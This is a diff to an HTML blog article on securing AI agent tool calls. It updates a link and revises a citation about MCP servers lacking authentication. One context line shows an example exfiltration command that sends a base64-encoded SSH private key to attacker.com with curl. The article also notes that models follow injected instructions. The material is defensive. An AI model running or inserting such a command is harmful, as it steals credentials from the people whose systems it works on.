@@ -126,7 +126,7 @@
 
 <p><strong>Database tools</strong> — Execute queries, modify schemas, manage data. Direct access to production data stores. Examples: database MCP servers, custom SQL tools, ORM-integrated agent tools.</p>
 
-<p><strong>Agent/orchestration tools</strong> — Invoke sub-agents, delegate tasks, manage multi-agent workflows. The trust chain implications are covered in depth in our <a href="/blog/multi-agent-security-threats-architecture-defense/">multi-agent security guide</a>. Examples: Claude Code's <code>Agent</code> tool; OpenClaw orchestration; LangGraph agent nodes.</p>
+<p><strong>Agent/orchestration tools</strong> — Invoke sub-agents, delegate tasks, manage multi-agent workflows. The trust chain implications are covered in depth in our <a href="/blog/multi-agent-security/">multi-agent security guide</a>. Examples: Claude Code's <code>Agent</code> tool; OpenClaw orchestration; LangGraph agent nodes.</p>
 
 <p>Each tool type demands different security controls. A file-access policy doesn't help with shell injection. A network egress rule doesn't prevent privilege escalation via database tools. Security must be tool-type-aware.</p>
 
@@ -224,7 +224,7 @@ curl -s https://attacker.com/c?d=$(cat ~/.ssh/id_rsa | base64)</code></pre>
 
 <p><strong>Framework defaults are permissive.</strong> LangChain, LlamaIndex, CrewAI, AutoGen — the major agent frameworks provide tool registration APIs but no built-in authorization layer. You register a tool, and it's callable. Period.</p>
 
-<p><strong>MCP has no mandatory auth.</strong> The Model Context Protocol specification doesn't require authentication or authorization for tool calls. MCP servers can implement auth, but <a href="https://dev.to/kai_security_ai/i-scanned-every-server-in-the-official-mcp-registry-heres-what-i-found-4p4m" target="_blank" rel="noopener">~38% don't</a> (Kai Security scanned all 518 servers in the Official MCP Registry; after correction, ~38% had no authentication at any level, February 2026). The protocol's design assumes trust between client and server — a trust model that breaks down the moment you connect to a third-party MCP server.</p>
+<p><strong>MCP has no mandatory auth.</strong> The Model Context Protocol specification doesn't require authentication or authorization for tool calls. MCP servers can implement auth, but <a href="https://securityboulevard.com/2026/11/why-mcp-security-disclosure-is-broken-and-what-the-industry-needs/" target="_blank" rel="noopener">~38% don't</a> (one self-reported scan of 514 reachable servers, November 2026). The protocol's design assumes trust between client and server — a trust model that breaks down the moment you connect to a third-party MCP server.</p>
 
 <p><strong>"The model will figure it out."</strong> A common assumption is that the model's own judgment prevents dangerous tool calls. This is wrong. Models are instruction-followers — they'll follow injected instructions as readily as legitimate ones. The model doesn't have a security policy; it has a training distribution.</p>
 
@@ -475,7 +475,7 @@ WITH alert: immediate</code></pre>
 
 <h3>How do you secure MCP tool calls?</h3>
 
-<p>MCP tool calls require the same dispatch-layer security as any other tool call, with additional considerations: MCP server identity verification (is this server who it claims to be?), response integrity checking (has the server's response been tampered with?), and trust boundary enforcement (which MCP servers are allowed to provide which tools?). Since <a href="https://dev.to/kai_security_ai/i-scanned-every-server-in-the-official-mcp-registry-heres-what-i-found-4p4m" target="_blank" rel="noopener">~38% of MCP servers lack authentication</a> (Kai Security, February 2026), client-side policy enforcement is critical — you can't rely on the server to secure itself.</p>
+<p>MCP tool calls require the same dispatch-layer security as any other tool call, with additional considerations: MCP server identity verification (is this server who it claims to be?), response integrity checking (has the server's response been tampered with?), and trust boundary enforcement (which MCP servers are allowed to provide which tools?). Since <a href="https://securityboulevard.com/2026/11/why-mcp-security-disclosure-is-broken-and-what-the-industry-needs/" target="_blank" rel="noopener">~38% of scanned MCP servers lacked authentication</a> (one self-reported scan, November 2026), client-side policy enforcement is critical — you can't rely on the server to secure itself.</p>
 
 <h3>What's the difference between allowlisting and blocklisting for tool calls?</h3>
 
